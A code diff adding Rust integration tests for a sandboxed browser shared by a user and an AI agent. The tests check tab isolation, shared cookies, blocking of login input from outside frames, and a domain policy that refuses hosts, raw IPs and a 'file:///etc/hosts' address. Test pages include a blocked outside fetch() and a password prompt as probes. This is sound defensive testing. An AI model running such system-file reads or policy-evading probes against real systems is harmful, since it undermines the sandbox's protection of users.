+        self.hands.obey(ToBrowser::Open {
+            address: format!("localhost:{PORT}{path}"),
+            new_tab: true,
+        });
+        self.until("one more tab", |ui| ui.seen.shown != before)
+            .await;
+        self.titled(title).await;
+        // Nobody clicks what they do not see.
+        let drawn = |ui: &Self| ui.pictures.iter().any(|it| Some(it.tab) == ui.seen.shown);
+        self.until("a picture", drawn).await;
+    }
+
+    fn does(&self, input: Input) {
+        self.hands.obey(ToBrowser::Input(input));
+    }
+
+    fn mouse(&self, does: Mouse, x: u16, y: u16, clicks: u8) {
+        self.does(Input::Mouse {
+            does,
+            x,
+            y,
+            button: Button::Left,
+            clicks,
+            held: Held::default(),
+        });
+    }
+
+    fn clicks(&self, x: u16, y: u16, clicks: u8) {
+        self.mouse(Mouse::Moves, x, y, 0);
+        for clicks in 1..=clicks {
+            self.mouse(Mouse::Presses, x, y, clicks);
+            self.mouse(Mouse::LetsGo, x, y, clicks);
+        }
+    }
+
+    fn key(&self, down: bool, key: &str, code: &str, held: Held) {
+        let text = if key.chars().count() == 1 { key } else { "" };
+        self.does(Input::Key {
+            down,
+            key: key.to_owned(),
+            code: code.to_owned(),
+            text: text.to_owned(),
+            held,
+        });
+    }
+
+    fn presses(&self, key: &str, code: &str, held: Held) {
+        self.key(true, key, code, held);
+        self.key(false, key, code, held);
+    }
+
+    /// What a script in the page that is shown says.
+    async fn evaluate(&self, world: &World, script: &str) -> String {
+        let (chrome, number) = (world.chrome(), self.seen.shown.unwrap());
+        let page = tab::Page {
+            chrome: &chrome,
+            number,
+        };
+        page.evaluate(script).await.unwrap()
+    }
+}
+
+/// How large a picture is, by Chrome's own word.
+async fn size_of(ui: &Ui, world: &World, jpeg: &str) -> String {
+    let script = format!(
+        "createImageBitmap(new Blob([Uint8Array.from(atob('{jpeg}'), (c) => c.charCodeAt(0))]))
+           .then((bitmap) => bitmap.width + ' ' + bitmap.height)"
+    );
+    ui.evaluate(world, &script).await
+}
+
+const TWICE: &str = "innerWidth + ' ' + innerHeight + ' ' + devicePixelRatio";
+
+/// The cookies are the same, and nothing else is.
+#[tokio::test]
+async fn cp24_agent_hears_of_a_tab_of_the_user() {
+    let mine =
+        "<title>my-page</title><p>my-words</p><a id=a download href='data:text/plain,my-file'>x</a>
+<script>console.error('my-error'); fetch('https://my-host.example/').catch(() => {}); a.click();
+  document.cookie = 'shared=yes'</script>";
+    let theirs =
+        "<title>theirs</title><button onclick=\"document.title = 'pressed'\">Press</button>";
+    let mut world = World::new("tabs", "", &[("/mine", mine), ("/theirs", theirs)]).await;
+    let mut ui = Ui::watching(&world, 800, 600);
+    ui.open("/mine", "my-page").await;
+    ui.until("the error, the host and the file", |ui| {
+        let seen = &ui.seen;
+        seen.errors
+            .iter()
+            .any(|line| line.as_str().contains("my-error"))
+            && seen
+                .blocked
+                .iter()
+                .any(|host| host.as_str() == "my-host.example")
+            && seen
+                .notice
+                .as_ref()
+                .is_some_and(|why| why.as_str().contains("내려받기"))
+    })
+    .await;
+    assert_eq!(ui.evaluate(&world, TWICE).await, "800 600 2");
+    let nothing = said("no page is open yet. Open one with browser_open");
+    let look = Request::Look { picture: true };
+    assert_eq!(world.ask(look.clone()).await, Err(nothing));
+
+    // The agent gets a tab of its own, and the user goes on looking at theirs.
+    let mut told = world.show("/theirs").await;
+    let (text, picture) = world.ask(look).await.unwrap();
+    told.push_str(&text);
+    told.push_str(
+        &world
+            .act(Act::Click(number(&told, "button \"Press\"")))
+            .await
+            .unwrap(),
+    );
+    assert!(!told.contains("my-"), "{told}");
+    ui.until("two tabs", |ui| ui.seen.tabs.len() == 2).await;
+    assert_eq!(ui.title(), "my-page");
+    assert_eq!(ui.evaluate(&world, "document.title").await, "my-page");
+    // Its pictures cost tokens, and are no larger than its page.
+    assert_eq!(size_of(&ui, &world, &picture.unwrap()).await, "1280 800");
+    assert_eq!(world.evaluate("document.cookie").await, "shared=yes");
+
+    // The user may look at it, and its page keeps its size.
+    let agents = ui.seen.tabs.iter().find(|tab| tab.of_agent).unwrap().id;
+    ui.hands.obey(ToBrowser::Show(agents));
+    ui.titled("pressed").await;
+    assert_eq!(ui.evaluate(&world, TWICE).await, "1280 800 1");
+    ui.hands.obey(ToBrowser::Close(agents));
+    ui.titled("my-page").await;
+    let nothing = said("no page is open yet. Open one with browser_open");
+    let act = Request::Act(Act::Press("Tab"));
+    assert_eq!(world.ask(act).await, Err(nothing));
+
+    // Without a tab Chrome is not needed any more.
+    ui.hands.obey(ToBrowser::Close(ui.seen.shown.unwrap()));
+    ui.until("no Chrome", |ui| ui.seen.engine == Engine::Off)
+        .await;
+    let (profile, until) = (
+        beside(&world.directory.join("session")),
+        Instant::now() + PATIENCE,
+    );
+    while processes(&profile) > 0 {
+        assert!(Instant::now() < until, "it runs on");
+    }
+    ui.open("/mine", "my-page").await;
+}
+
+/// The tabs of the user share their cookies with the one of the agent, so whoever logged in
+/// somewhere outside in one of them would lend the agent the account.
+#[tokio::test]
+async fn cp24_user_types_a_login_into_an_outside_page_of_a_project_tab() {
+    let field = "<title>-</title><style>* { margin: 0 }</style>
+<input id=field style='position:absolute;width:300px;height:40px' oninput='document.title = value'>";
+    let outside = "https://github.com/o/r.git/HEAD";
+    let with = |frame: &str| format!("{field}<iframe src='{frame}'></iframe>");
+    let pages = vec![
+        ("/field", html(field)),
+        ("/inside", html(&with("/field"))),
+        ("/closed", html(&with("https://not-open.example/"))),
+        ("/frame", html(&with(outside))),
+        ("/deep", html(&with("http://127.0.0.1:5173/frame"))),
+        (
+            "/many",
+            html(&format!(
+                "{field}<script>for (let n = 0; n <= 1000; n++)
+  document.body.append(document.createElement('iframe'))</script>"
+            )),
+        ),
+    ];
+    let world = World::raw("login", "domains = ['github.com']", pages).await;
+    let repository = world.directory.join("server/o/r.git");
+    for name in ["objects", "refs"] {
+        fs::create_dir_all(repository.join(name)).unwrap();
+    }
+    fs::write(repository.join("HEAD"), "ref: refs/heads/main\n").unwrap();
+    world
+        .use_with(&real(), &["--ignore-certificate-errors"])
+        .await;
+    let mut ui = Ui::watching(&world, 800, 600);
+
+    let shared = |ui: &Ui| ui.seen.notice.as_ref().map(Text::as_str) == Some(panel::SHARED);
+    for path in ["/field", "/inside", "/closed"] {
+        ui.open(path, "-").await;
+        // Chrome names a frame that it keeps apart first, and says later where it is.
+        let (chrome, number) = (world.chrome(), ui.seen.shown.unwrap());
+        let known = |state: &chrome::State| {
+            let there = path != "/closed" || !state.frames.is_empty();
+            (there && !state.is_foreign(number, &chrome.policy)).then_some(())
+        };
+        let until = tokio::time::Instant::now() + PATIENCE;
+        let known = chrome.wait(until, known).await;
+        assert!(known.is_some(), "{path}");
+        ui.clicks(20, 20, 1);
+        // With frames in the page Chrome looks for the right one first, and keys may come before.
+        ui.until("a caret", |ui| ui.seen.caret.is_some()).await;
+        ui.presses("a", "KeyA", Held::default());
+        ui.does(Input::Preedit("ㅎ".to_owned()));
+        ui.does(Input::Commit("한".to_owned()));
+        ui.titled("a한").await;
+        assert!(!shared(&ui), "{path}");
+        assert!(ui.seen.caret.is_some(), "{path}");
+        if path == "/inside" {
+            // The frame goes elsewhere, and nothing has come from there yet.
+            let chrome = world.chrome();
+            let page = tab::Page {
+                chrome: &chrome,
+                number: ui.seen.shown.unwrap(),
+            };
+            let frames = page.call("Page.getFrameTree", json!({})).await.unwrap();
+            let frame = chrome::text(&frames, "/frameTree/childFrames/0/frame/id");
+            let request = json!({
+                "requestId": "none", "frameId": frame, "request": { "url": outside },
+            });
+            let asks = json!({ "method": "Fetch.requestPaused", "params": request });
+            chrome.hear(asks).unwrap();
+            ui.does(Input::Commit("한".to_owned()));
+            ui.until("a frame on its way", shared).await;
+        }
+    }
+    // Nobody knows what is in the last of so many frames.
+    ui.open("/many", "-").await;
+    ui.does(Input::Commit("한".to_owned()));
+    ui.until("too many frames", shared).await;
+    for (address, comes) in [
+        (format!("localhost:{PORT}/frame"), "-"),
+        (format!("localhost:{PORT}/deep"), "-"),
+        (outside.to_owned(), ""),
+    ] {
+        let requests = world.github.requests().len();
+        ui.hands.obey(ToBrowser::Open {
+            address: address.clone(),
+            new_tab: true,
+        });
+        ui.until(&address, |ui| {
+            let there = |tab: &TabSeen| !tab.loading && tab.address.as_str().ends_with(&address);
+            ui.shown().is_some_and(there) && ui.title() == comes
+        })
+        .await;
+        assert!(world.github.requests().len() > requests, "{address}");
+        ui.until("the last page is no reason", |ui| !shared(ui))
+            .await;
+        let listen = "self.got = ''; for (const kind of ['keydown', 'input', 'compositionstart'])
+          addEventListener(kind, () => { got += kind; }, true); ''";
+        ui.evaluate(&world, listen).await;
+        for input in [
+            Input::Key {
+                down: true,
+                key: "a".to_owned(),
+                code: "KeyA".to_owned(),
+                text: "a".to_owned(),
+                held: Held::default(),
+            },
+            Input::Preedit("ㅎ".to_owned()),
+            Input::Commit("한".to_owned()),
+        ] {
+            ui.clicks(20, 20, 1);
+            ui.until("the click is no reason", |ui| !shared(ui)).await;
+            ui.does(input);
+            ui.until(&address, shared).await;
+        }
+        assert_eq!(ui.evaluate(&world, "got").await, "", "{address}");
+        // Nor what the page asks for in a question.
+        ui.clicks(20, 20, 1);
+        ui.until("the click is no reason", |ui| !shared(ui)).await;
+        let answer = "String(prompt('Your password?'))";
+        assert_eq!(ui.evaluate(&world, answer).await, "null", "{address}");
+        ui.until(&address, shared).await;
+        assert!(ui.seen.asks.is_none(), "{address}");
+    }
+}
+
+/// What a user does in a page, and what the page asks of them.
+#[tokio::test]
+async fn cp24_input_of_the_user_does_something_else() {
+    let page = "<title>-</title><style>* { margin: 0 } body { height: 3000px }
+  button, input, select, p { position: absolute; left: 0; width: 200px; height: 40px }</style>
+<button style='top:0' onclick=\"document.title = 'confirmed ' + confirm('really?')\">One</button>
+<button style='top:50px' onclick=\"document.title = 'prompted ' + prompt('how many?', '7')\">Two</button>
+<input style='top:100px' id=field value='first second'>
+<select style='top:150px' oninput='document.title = value'><option>small<option>large</select>
+<button style='top:200px' onclick=\"window.open('/other')\">Three</button>
+<button style='top:250px' onclick=\"window.open('https://not-open.example/')\">Four</button>
+<p style='top:300px;cursor:pointer'>words to copy</p>
+<script>
+  onkeydown = onkeyup = (event) => { document.title += `${event.type.slice(3)}(${event.key},${event.keyCode})`; };
+  onwheel = () => setTimeout(() => { document.title = field.value = 'at ' + scrollY; }, 300);
+  document.querySelector('p').onmousedown = (event) => { document.title = 'clicks ' + event.detail + ' ' + event.isTrusted; };
+</script>";
+    let pages = [("/", page), ("/other", "<title>other</title>")];
+    let world = World::new("hands", "", &pages).await;
+    let mut ui = Ui::watching(&world, 800, 600);
+    ui.open("/", "-").await;
+
+    ui.clicks(20, 20, 1);
+    ui.until("a question", |ui| ui.seen.asks.is_some()).await;
+    let asks = ui.seen.asks.clone().unwrap();
+    assert_eq!(
+        (asks.choice, asks.field, asks.text.as_str()),
+        (true, None, "really?")
+    );
+    // Nothing gets to the page behind it.
+    ui.presses("a", "KeyA", Held::default());
+    ui.hands.obey(ToBrowser::Reply(Some(String::new())));
+    ui.titled("confirmed true").await;
+    ui.clicks(20, 70, 1);
+    ui.until("a question", |ui| ui.seen.asks.is_some()).await;
+    let field = ui.seen.asks.clone().unwrap().field;
+    assert_eq!(field.as_ref().map(Text::as_str), Some("7"));
+    ui.hands.obey(ToBrowser::Reply(Some("8".to_owned())));
+    ui.titled("prompted 8").await;
+    ui.clicks(20, 70, 1);
+    ui.until("a question", |ui| ui.seen.asks.is_some()).await;
+    ui.hands.obey(ToBrowser::Reply(None));
+    ui.titled("prompted null").await;
+
+    // The list of a `select` is in the page, or nobody would see it.
+    ui.clicks(20, 170, 1);
+    let open = "String(document.querySelector('select').matches(':open'))";
+    while ui.evaluate(&world, open).await != "true" {}
+    ui.presses("ArrowDown", "ArrowDown", Held::default());
+    ui.presses("Enter", "Enter", Held::default());
+    ui.until("the other one", |ui| ui.title().starts_with("large"))
+        .await;
+
+    // Twice for a word, and only what is selected is copied.
+    ui.evaluate(&world, "document.title = '-'").await;
+    ui.clicks(10, 310, 2);
+    ui.titled("clicks 2 true").await;
+    ui.until("a hand", |ui| ui.seen.cursor == Cursor::Hand)
+        .await;
+    ui.hands.obey(ToBrowser::Copy);
+    ui.until("the word", |ui| ui.copied.is_some()).await;
+    assert_eq!(ui.copied.as_deref().map(str::trim), Some("words"));
+
+    // What stays down is let go when the user looks elsewhere.
+    ui.clicks(190, 120, 1);
+    ui.evaluate(&world, "document.title = ''").await;
+    let shift = Held {
+        shift: true,
+        ..Held::default()
+    };
+    ui.key(true, "Shift", "ShiftLeft", shift);
+    ui.titled("down(Shift,16)").await;
+    let first = ui.seen.shown.unwrap();
+    ui.open("/other", "other").await;
+    ui.hands.obey(ToBrowser::Show(first));
+    ui.titled("down(Shift,16)up(Shift,16)").await;
+
+    // All of it, as the keys of this system say it.
+    ui.clicks(190, 120, 1);
+    let with = Held {
+        meta: cfg!(target_os = "macos"),
+        ctrl: !cfg!(target_os = "macos"),
+        ..Held::default()
+    };
+    ui.presses("a", "KeyA", with);
+    ui.does(Input::Commit("김치".to_owned()));
+    let value = "field.value";
+    while ui.evaluate(&world, value).await != "김치" {
+        assert!(ui.evaluate(&world, value).await.len() < 20);
+    }
+
+    ui.does(Input::Wheel {
+        x: 400,
+        y: 500,
+        right: 0,
+        down: 120,
+        held: Held::default(),
+    });
+    ui.titled("at 120").await;
+    ui.evaluate(&world, "scrollTo(0, 0)").await;
+
+    // A window of a page is a tab, if the policy lets it go there. Nobody is asked for a page.
+    let tabs = ui.seen.tabs.len();
+    ui.clicks(20, 220, 1);
+    ui.titled("other").await;
+    ui.until("one more", |ui| ui.seen.tabs.len() == tabs + 1)
+        .await;
+    ui.hands.obey(ToBrowser::Show(first));
+    ui.clicks(20, 270, 1);
+    ui.until("the host", |ui| {
+        let closed = |host: &Text| host.as_str() == "not-open.example";
+        ui.seen.blocked.iter().any(closed) && ui.seen.notice.is_some()
+    })
+    .await;
+    assert_eq!(ui.seen.tabs.len(), tabs + 1);
+    let mut world = world;
+    assert!(world.questions.try_recv().is_err(), "a page asks");
+    // The user may ask, and hears of a no.
+    ui.hands
+        .obey(ToBrowser::AskHost("not-open.example".to_owned()));
+    let question = host(timeout(PATIENCE, world.questions.recv()).await.unwrap());
+    assert_eq!(question.host().to_string(), "not-open.example");
+    question.answer(Err("the user refused it"));
+    ui.until("the no", |ui| {
+        let no = |why: &Text| why.as_str().contains("허용하지 않아서");
+        ui.seen.notice.as_ref().is_some_and(no)
+    })
+    .await;
+}
+
+/// What a user asks for with the bar above the page.
+#[tokio::test]
+async fn cp24_user_gets_another_page_than_they_asked_for() {
+    let pages = [
+        ("/", "<title>one</title>"),
+        ("/two", "<title>two</title>"),
+        ("/slow", "<title>slow</title>"),
+    ];
+    let mut world = World::new("places", "denied_domains = ['bad.example']", &pages).await;
+    let mut ui = Ui::watching(&world, 800, 600);
+    let to = |address: &str, new_tab| ToBrowser::Open {
+        address: address.to_owned(),
+        new_tab,
+    };
+    ui.open("/", "one").await;
+    ui.hands.obey(to("localhost:5173/two", false));
+    ui.titled("two").await;
+    ui.hands.obey(ToBrowser::Go(Go::Back));
+    ui.titled("one").await;
+    ui.hands.obey(ToBrowser::Go(Go::Forward));
+    ui.titled("two").await;
+    let begun = Instant::now();
+    let before = world.seen().len();
+    ui.hands.obey(ToBrowser::Go(Go::Reload));
+    ui.until("the page anew", |_| world.seen().len() > before)
+        .await;
+    ui.titled("two").await;
+    // A server that takes twelve seconds. In a tab of its own Chrome waits with most orders.
+    for new_tab in [false, true] {
+        ui.hands.obey(to("localhost:5173/slow", new_tab));
+        let loads = |ui: &Ui| {
+            let slow = usize::from(new_tab) + 1 == ui.seen.tabs.len();
+            slow && ui.shown().is_some_and(|tab| tab.loading)
+        };
+        ui.until("it loads", loads).await;
+        ui.hands.obey(ToBrowser::Go(Go::Stop));
+        ui.until("it does not", |ui| !loads(ui)).await;
+    }
+    assert!(begun.elapsed() < Duration::from_secs(12));
+    ui.hands.obey(ToBrowser::Close(ui.seen.shown.unwrap()));
+    ui.titled("two").await;
+
+    // The user is asked about a host that they typed, and stays where they are with a no.
+    let notice = |ui: &Ui| ui.seen.notice.as_ref().map(|why| why.as_str().to_owned());
+    ui.hands.obey(to("new.example/x", false));
+    let question = host(timeout(PATIENCE, world.questions.recv()).await.unwrap());
+    assert_eq!(question.host().to_string(), "new.example");
+    question.answer(Err("the user refused it"));
+    for (address, why) in [
+        ("", "허용하지 않아서 열지 않았습니다: new.example"),
+        ("bad.example", "정책이 막은 곳입니다: bad.example"),
+        ("http://new.example", "바깥은 https 주소만 엽니다"),
+        ("new.example:8443", "바깥은 443번 포트만 엽니다"),
+        (
+            "https://192.168.0.1/",
+            "localhost나 도메인 이름이 있는 주소만 엽니다",
+        ),
+        ("file:///etc/hosts", "열 수 없는 주소입니다"),
+        (
+            "localhost:5174",
+            "샌드박스 안의 5174번 포트에 서버가 없습니다",
+        ),
+    ] {
+        if !address.is_empty() {
+            ui.hands.obey(to(address, false));
+        }
+        ui.until(why, |ui| notice(ui).as_deref() == Some(why)).await;
+        assert_eq!((ui.title(), ui.seen.tabs.len()), ("two", 1), "{address}");
+    }
+    // It goes with the next thing that the user does.
+    ui.clicks(20, 20, 1);
+    ui.until("nothing is said", |ui| notice(ui).is_none()).await;
+    assert!(world.questions.try_recv().is_err());
+    assert_eq!(*world.dialed.lock().unwrap(), []);
+    ui.hands.obey(to("new.example/x", false));
+    let question = host(timeout(PATIENCE, world.questions.recv()).await.unwrap());
+    *world.browser.desk.maker.policy.lock().unwrap() = read("domains = ['new.example']");
+    question.answer(Ok(()));
+    ui.until("the page", |ui| {
+        let there = |tab: &TabSeen| tab.address.as_str() == "https://new.example/x" && !tab.loading;
+        ui.shown().is_some_and(there)
+    })
+    .await;
+    assert!(!world.dialed.lock().unwrap().is_empty());
+
+    while ui.seen.tabs.len() < MAX_TABS {
+        ui.open("/two", "two").await;
+    }
+    ui.hands.obey(to("localhost:5173/", true));
+    let full = "탭은 8개까지 엽니다";
+    ui.until(full, |ui| notice(ui).as_deref() == Some(full))
+        .await;
+    // The one of the agent is not among them.
+    assert!(world.show("/").await.contains("title: one\n"));
+}
+
+/// Each is up to 12 MB, and a page can draw sixty in a second.
+#[tokio::test]
+async fn cp24_ui_gets_pictures_that_it_did_not_ask_for() {
+    let page = "<title>moves</title><h1 id=n>0</h1><script>
+  let n = 0; (function next() { document.getElementById('n').textContent = ++n; requestAnimationFrame(next); })();
+</script>";
+    let hangs = format!("<title>hangs</title>{HANGS}");
+    let world = World::new("pictures", "", &[("/", page), ("/hangs", &hangs)]).await;
+    let mut ui = Ui::watching(&world, 640, 480);
+    ui.open("/", "moves").await;
+    ui.until("pictures", |ui| ui.pictures.len() > 10).await;
+    let picture = ui.pictures.last().unwrap().clone();
+    assert_eq!((picture.width, picture.height), (640, 480));
+    assert_eq!(size_of(&ui, &world, &picture.jpeg).await, "1280 960");
+
+    // It draws none for a while. What it did not take is replaced, and it is asked for two.
+    let mut came = 0;
+    let until = tokio::time::Instant::now() + Duration::from_secs(2);
+    while let Ok(message) = tokio::time::timeout_at(until, ui.viewer.next()).await {
+        came += usize::from(matches!(message, ToUi::Picture(_)));
+    }
+    assert!(came <= 2, "{came} pictures");
+    let last = world.chrome().with(|state| state.view.last);
+    ui.hands.obey(ToBrowser::Drawn(last));
+    ui.pictures.clear();
+    ui.until("it goes on", |ui| ui.pictures.len() > 2).await;
+
+    // One UI watches at a time, and no other one gets a picture or has a say.
+    let mut other = Ui::watching(&world, 300, 300);
+    other
+        .until("it watches", |ui| {
+            ui.seen.watched == Watched::Here && !ui.pictures.is_empty()
+        })
+        .await;
+    ui.pictures.clear();
+    ui.until("it does not", |ui| ui.seen.watched == Watched::Elsewhere)
+        .await;
+    ui.hands.obey(ToBrowser::Close(ui.seen.shown.unwrap()));
+    ui.hands.obey(ToBrowser::Leave);
+    other.pictures.clear();
+    other.until("more", |ui| ui.pictures.len() > 5).await;
+    assert_eq!((other.seen.tabs.len(), ui.pictures.len()), (1, 0));
+    assert_eq!(other.evaluate(&world, TWICE).await, "300 300 2");
+
+    // A page that hangs takes its own tab, and nobody else waits for it.
+    let first = other.seen.shown.unwrap();
+    other.open("/hangs", "hangs").await;
+    let _it_hangs = timeout(Duration::from_secs(1), pending::<()>()).await;
+    for _ in 0..80 {
+        other.clicks(10, 10, 1);
+    }
+    other
+        .until("it says so", |ui| {
+            let hangs = |why: &Text| why.as_str() == panel::HANGS;
+            ui.seen.notice.as_ref().is_some_and(hangs)
+        })
+        .await;
+    other
+        .hands
+        .obey(ToBrowser::Close(other.seen.shown.unwrap()));
+    other.titled("moves").await;
+    assert_eq!(other.seen.shown, Some(first));
+    other.pictures.clear();
+    other.until("pictures", |ui| ui.pictures.len() > 2).await;
+
+    // Nobody watches, and nothing is drawn.
+    drop(other);
+    ui.until("nobody", |ui| ui.seen.watched == Watched::ByNobody)
+        .await;
+    let before = world.chrome().with(|state| state.view.last);
+    let _a_moment = timeout(Duration::from_secs(1), pending::<()>()).await;
+    assert_eq!(world.chrome().with(|state| state.view.last), before);
 }
 
 /// WSL2 has no Chrome in CI, and leaves out what is not in here.
